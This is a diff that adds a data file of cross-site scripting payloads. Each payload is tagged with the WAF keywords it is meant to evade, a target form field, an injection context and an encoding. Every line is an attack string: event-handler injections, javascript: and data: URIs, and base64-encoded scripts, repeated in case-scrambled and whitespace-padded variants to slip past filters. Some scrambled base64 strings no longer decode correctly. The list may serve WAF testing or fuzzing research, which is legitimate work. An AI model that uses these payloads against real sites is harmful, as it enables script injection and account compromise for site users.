@@ -1,0 +1,2059 @@
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><img src=x onerror=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><iMG src=x onerror=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><img src=x OnERror=cOnfIRm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><iMg Src=x oneRrOr=CONFiRM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><img src=x OnErrOR=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"> <img src = x onerror = confirm ( 1 ) > 
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><Img src=x oneRroR=ConFIRM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><Img src=x oneRror=cOnfirM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><svg onload=prompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><svg onloaD=prompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><sVg ONLOaD=ProMPt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><svg OnlOaD=PRompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><SVg onload=prompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"> <svg onload = prompt ( 1 ) > 
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><SVG onloaD=promPT(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><Svg ONlOaD=promPt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><body onpageshow=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><body onpageshow=coNFIRM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]'><body onpageshow=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><bODY onpageshow=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><BOdy onpageshow=confiRM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><boDY OnpAgesHoW=confirM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"> <body onpageshow = confirm ( 1 ) > 
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr|ENCODING:utf8]"><body OnpaGeshow=cONfirM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><img src=x onerror=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><iMg SRc=x oNERrOr=confirM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'> <img src = x onerror = confirm ( 1 ) > 
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><iMg src=x onerror=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><img src=x OnErROR=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><iMg Src=x ONeRROr=coNfiRm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><img src=x oNERrOR=ConFIRM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><img src=x oNError=ConfiRM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><svg onload=prompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'> <svg onload = prompt ( 1 ) > 
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><svG onload=prompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><SVG OnLOAD=pROmpt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><svg oNLoAd=PROMpt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><SvG oNloaD=pRompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><svg onLoaD=prompt(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><svg OnlOaD=pRoMpT(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><body onpageshow=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><body onpageshow=CoNfIRm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'>	<body	onpageshow	=	confirm	(	1	)	>	
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><boDY onpageshow=confirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><bODy onpageshow=COnfirM(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_single|ENCODING:utf8]'><bOdy onpagesHoW=COnfirm(1)>
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] autofocus onfocus=prompt(1) foo=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] AutofocUs onfocus=PrOMpT(1) FOo=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] autofoCus ONFocus=proMPt(1) foo=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] autofocus OnFOCUS=prompt(1) foo=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] autofocus onfocus=PRomPT(1) foo=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8]
+autofocus
+onfocus
+=
+prompt
+(
+1
+)
+
+foo
+=
+
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] autofocus onfocus=PRoMPT(1) foo=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] onmouseover=confirm(1) x=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] OnmOusEover=CONfiRm(1) X=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] onmouseover = confirm ( 1 )  x = 
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] onmouseover=COnfiRM(1) x=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] OnmouseOveR=confirm(1) x=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] ONMoUseovEr=cOnfirm(1) X=
+[WAF:script,alert|FIELD:search|CONTEXT:html_attr_none|ENCODING:utf8] onmouseover=COnfiRm(1) x=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onfocus=alert(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" oNfoCUs=ALert(1) aUtofocUs="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onfocus=AlErt(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onfocus = alert ( 1 )  autofocus = "
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" ONFOCuS=alert(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" oNfOcus=alert(1) autoFOcUs="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onfocus=aLeRT(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]' onfocus=alert(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onblur=alert(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onbLUr=alert(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]` onblur=alert(1) autofocus=`
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onblur=aLErT(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onbLuR=aLeRT(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]"	onblur	=	alert	(	1	)		autofocus	=	"
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onblur=AlerT(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" oNbluR=aLert(1) AutofoCus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onchange=alert(1) value="a
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onchange=alERt(1) value="a
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onchange=aLeRt(1) value="a
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]"	onchange	=	alert	(	1	)		value	=	"a
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" oNChAnGE=aLeRT(1) value="a
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" OncHANge=alert(1) value="a
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" oNchanGe=ALeRT(1) vaLUe="A
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onselect=alert(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]` onselect=alert(1) autofocus=`
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onselect = alert ( 1 )  autofocus = "
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onselect=alerT(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onSelecT=aLert(1) AutofOcUS="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onselect=aLErT(1) autofocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onsElEct=aLeRT(1) aUtOfocus="
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onsubmit=alert(1)
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]' onsubmit=alert(1)
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onsubMit=aLert(1)
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" ONsUBmiT=alert(1)
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" oNSuBmit=alerT(1)
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onsubmit=alErT(1)
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onsubmit=AlErt(1)
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr|ENCODING:utf8]" onsubmit = alert ( 1 ) 
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onfocus=alert(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' ONfocUS=alert(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onfocus = alert ( 1 )  autofocus = '
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onFOcuS=ALERt(1) autofOcuS='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onfocus=aLERT(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onfocus=ALERT(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' oNfocus=alErt(1) autOfoCuS='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeydown=alert(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' oNkeydown=aLert(1) autofoCuS='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onKeYdown=alERT(1) aUtofocuS='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]'	onkeydown	=	alert	(	1	)		autofocus	=	'
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeydown=alERT(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeydown=AlErt(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' OnKeYdown=alert(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeyup=alert(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeyup = alert ( 1 )  autofocus = '
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeyuP=aLErt(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeyup=aLErT(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' onkeyup=ALeRt(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' oNkeYUp=alert(1) autofocus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_single|ENCODING:utf8]' OnKEyUP=aLert(1) autOfOCus='
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onkeypress=alert(1) foo=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] OnkEyPresS=alert(1) foo=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onkeypress=ALERT(1) foo=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8]	onkeypress	=	alert	(	1	)		foo	=	
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] ONKeypress=AlERt(1) foo=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] OnKeYpresS=aLerT(1) fOo=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onkeypress=aLERT(1) foo=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onclick=alert(1) bar=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] oNClIcK=alert(1) bar=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onclick=AlERT(1) bar=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onCLick=AlerT(1) baR=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onclick=ALeRt(1) bar=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] oNCLick=ALert(1) bar=
+[WAF:script,onerror|FIELD:username|CONTEXT:html_attr_none|ENCODING:utf8] onclick = alert ( 1 )  bar = 
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondblclick=prompt(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondblclick=PROMPT(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondblclick=PrOMPt(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]"	ondblclick	=	prompt	(	1	)		autofocus	=	"
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" onDblclIcK=prompT(1) autofoCUS="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oNdBlClick=prOmPT(1) autoFOCUs="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrag=confirm(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrag=confIrm(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrag=cONFIRm(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]"	ondrag	=	confirm	(	1	)		autofocus	=	"
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oNDraG=coNfirM(1) auTOFOCus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]' ondrag=confirm(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ONdrAg=cOnfirm(1) aUtofocuS="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrop=prompt(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrop = prompt ( 1 )  autofocus = "
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]` ondrop=prompt(1) autofocus=`
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrop=Prompt(1) aUtofoCUs="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrop=PrOMpt(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ondrop=PRoMPt(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" ONdrop=PRoMPt(1) auTofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oninput=confirm(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oNinput=coNFIRm(1) autofoCus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oninput=CoNFirm(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oninput = confirm ( 1 )  autofocus = "
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oninput=CoNfiRM(1) autofocus="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]' oninput=confirm(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr|ENCODING:utf8]" oninput=confIrm(1) AutofocuS="
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' oninvalid=prompt(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' oninvalid = prompt ( 1 )  autofocus = '
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' oninvalid=pRompt(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' oninvalid=pROmpT(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]` oninvalid=prompt(1) autofocus=`
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' oninvalId=prOmpt(1) AuTOfocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' ONinvAlID=PRoMPT(1) aUtoFocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' onprogress=confirm(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' OnpROgrEss=cOnFIrm(1) AUTofocUs='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' onprogress=CONfirm(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]'
+onprogress
+=
+confirm
+(
+1
+)
+
+autofocus
+=
+'
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' onPRogrEss=CoNfiRM(1) AuTOfocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_single|ENCODING:utf8]' onprogress=CONFIRm(1) autofocus='
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onratechange=prompt(1) x=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] OnRaTeChAnGe=promPt(1) x=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onratechange=PrOMpT(1) x=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onratechange=PRoMpT(1) x=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] oNraTEchanGE=pROMPT(1) x=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onratechange = prompt ( 1 )  x = 
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onscroll=confirm(1) y=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onscroll=cOnFIrm(1) y=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onsCROll=Confirm(1) y=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onscroll = confirm ( 1 )  y = 
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] oNsCroll=coNfirm(1) y=
+[WAF:alert,onerror|FIELD:comment|CONTEXT:html_attr_none|ENCODING:utf8] onscroll=cONfiRM(1) y=
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]javascript:alert(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]jAvascRIpt:AlErT(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]JAVAScripT:ALerT(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]javascript : alert ( 1 ) 
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]jAvaScrIpt:aLerT(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]JAVasCRIPT:AleRT(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]&#106;avascript:alert(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data:text/html,<script>alert(1)</script>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data:text/HtMl,<scriPt>aLErT(1)</scRIpt>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data:text/html,<sCRiPt>aLeRT(1)</sCRiPt>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data:text/html,<scRIpT>alERt(1)</scRIpT>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data:text/html,<scrIPT>alert(1)</scrIPT>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data
+:
+text/html,
+<script>
+alert
+(
+1
+)
+
+</script>
+
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]dAta:tExT/HTMl,<SCRipT>alERt(1)</SCRipT>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]daTa:TExt/htmL;bAse64,PHNJcmlWdD5hBGvydCgxKTWvc2NyaXB0Pg==
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data:texT/htmL;baSe64,PHNJcmlwdD5HBGVYDCGXkTwvc2NYaXb0PG==
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]data : text/html ; base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg =  = 
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]//example.com/%0aalert(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]//example.com/%0aalert	(	1	)	
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]//ExampLE.com/%0AALert(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]//example.com/%0aALErt(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]//example.com/%0aaleRt(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]//exAmPle.COM/%0aAlerT(1)
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]https://example.com/#<img src=x onerror=alert(1)>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]https	:	//example.com/#	<img	src	=	x	onerror	=	alert	(	1	)	>	
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]https://example.com/#<img src=x onErroR=alert(1)>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]httPs://exAmple.com/#<imG src=X ONeRRoR=ALErt(1)>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]https://example.com/#<iMG src=x OnErRor=AleRt(1)>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]https://example.com/#<img src=x OnERRor=AlERT(1)>
+[WAF:script|FIELD:redirect|CONTEXT:url|ENCODING:utf8]Https://ExAmplE.Com/#<iMg SRC=x onErroR=aleRt(1)>
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]javascript:prompt(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]JAVAscRipT:PROmPT(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]jAVasCriPT:pRoMPt(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]javascript	:	prompt	(	1	)	
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]JAvasCripT:prOmpT(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]javascript%3aprompt(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]JavaScriPT:pRomPt(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]data:text/html,<script>confirm(1)</script>
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]data:text/html,<sCRiPT>confirm(1)</sCRiPT>
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]DaTA:TeXT/htMl,<sCript>coNfirm(1)</scrIPt>
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]data:text/html,<ScRIPt>CoNFIRM(1)</ScRIPt>
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]daTa:text/html,<scRIpt>COnfirm(1)</scRIpt>
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]data:text/html,<scrIPt>CoNFIRM(1)</scrIPt>
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]data : text/html, <script> confirm ( 1 )  </script> 
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]data:text/html;base64,PHNjcmlwdD5jb25maXJtKDEpPC9zY3JpcHQ+
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]data : text/html ; base64,PHNjcmlwdD5jb25maXJtKDEpPC9zY3JpcHQ+
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]DatA:texT/HtML;basE64,pHnJcmlWdd5jb25MaXjtKdeppc9zY3jpchq+
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]daTa:text/Html;baSE64,PHnJcMlWdd5Jb25MaxJTKDePPc9zY3jPcHQ+
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]//example.com/%0aprompt(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]//examPle.coM/%0aprompt(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]//example.com/%0aProMpt(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]//example.com/%0apROmpT(1)
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]//example.com/%0aprompt ( 1 ) 
+[WAF:alert|FIELD:profile|CONTEXT:url|ENCODING:utf8]//example.com/%0apROmPt(1)
